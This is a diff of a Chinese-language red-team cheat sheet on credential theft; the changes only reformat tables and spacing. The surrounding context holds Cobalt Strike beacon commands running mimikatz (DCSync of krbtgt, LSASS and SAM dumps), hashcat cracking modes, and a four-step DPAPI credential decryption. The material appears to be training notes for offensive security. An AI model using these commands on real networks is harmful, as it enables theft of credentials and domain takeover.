@@ -9,7 +9,7 @@
 ### 凭证类型
 
 | 类型 | 用途 |
-| ------|------|
+| ------ | ------ |
 | 明文密码 | 可直接用于所有身份验证方式 |
 | NTLM 哈希 | Pass-the-Hash, 破解还原明文 |
 | AES 密钥 | Kerberos 票据请求 (Overpass-the-Hash) |
@@ -134,7 +134,7 @@ beacon> mimikatz @lsadump::dcsync /user:DEV\krbtgt
 ## Mimikatz 命令速查
 
 | 命令 | 用途 | 权限要求 |
-| ------|------|----------|
+| ------ | ------ | ---------- |
 | `sekurlsa::logonpasswords` | 转储已登录用户凭据 | SYSTEM |
 | `sekurlsa::ekeys` | 转储 Kerberos 加密密钥 | SYSTEM |
 | `lsadump::sam` | 提取本地 SAM 哈希 | SYSTEM |
@@ -157,7 +157,7 @@ beacon> mimikatz @lsadump::dcsync /user:DEV\krbtgt
 ### Hashcat 攻击模式
 
 | 模式 | 参数 | 说明 |
-| ------|------|------|
+| ------ | ------ | ------ |
 | 字典攻击 | `-a 0` | 逐行尝试字典中每个密码 |
 | 字典+规则 | `-a 0 -r rule.file` | 对字典基础词进行变换 |
 | 掩码攻击 | `-a 3` | 基于位置控制密钥空间 |
@@ -190,7 +190,7 @@ hashcat -m 2100 dcc.txt wordlist
 ### 掩码字符集
 
 | 字符 | 含义 |
-|------|------|
+| ------ | ------ |
 | ?l | abcdefghijklmnopqrstuvwxyz |
 | ?u | ABCDEFGHIJKLMNOPQRSTUVWXYZ |
 | ?d | 0123456789 |
@@ -264,29 +264,34 @@ beacon> execute-assembly C:\Tools\Seatbelt\Seatbelt.exe WindowsVault
 ### 解密步骤
 
 **步骤 1: 找到凭据 blob**
+
 ```
 beacon> ls C:\Users\bfarmer\AppData\Local\Microsoft\Credentials
 # 输出: DFBE70A7E5CC19A398EBF1B96859CE5D
 ```
 
 **步骤 2: 获取主密钥 GUID**
+
 ```
 beacon> mimikatz dpapi::cred /in:C:\Users\bfarmer\AppData\Local\Microsoft\Credentials\DFBE70A7...
 # guidMasterKey : {bfc5090d-22fe-4058-...}
 ```
 
 **步骤 3a: 从 LSASS 缓存获取主密钥** (需要 SYSTEM)
+
 ```
 beacon> mimikatz !sekurlsa::dpapi
 # 查找匹配 GUID 的 MasterKey
 ```
 
 **步骤 3b: 通过 RPC 获取主密钥** (需要用户上下文)
+
 ```
 beacon> mimikatz dpapi::masterkey /in:C:\Users\bfarmer\AppData\Roaming\Microsoft\Protect\<SID>\<GUID> /rpc
 ```
 
 **步骤 4: 解密凭据**
+
 ```
 beacon> mimikatz dpapi::cred /in:C:\Users\bfarmer\AppData\Local\Microsoft\Credentials\DFBE70A7... /masterkey:<key>
 # 输出: TargetName, UserName, Credential (明文)
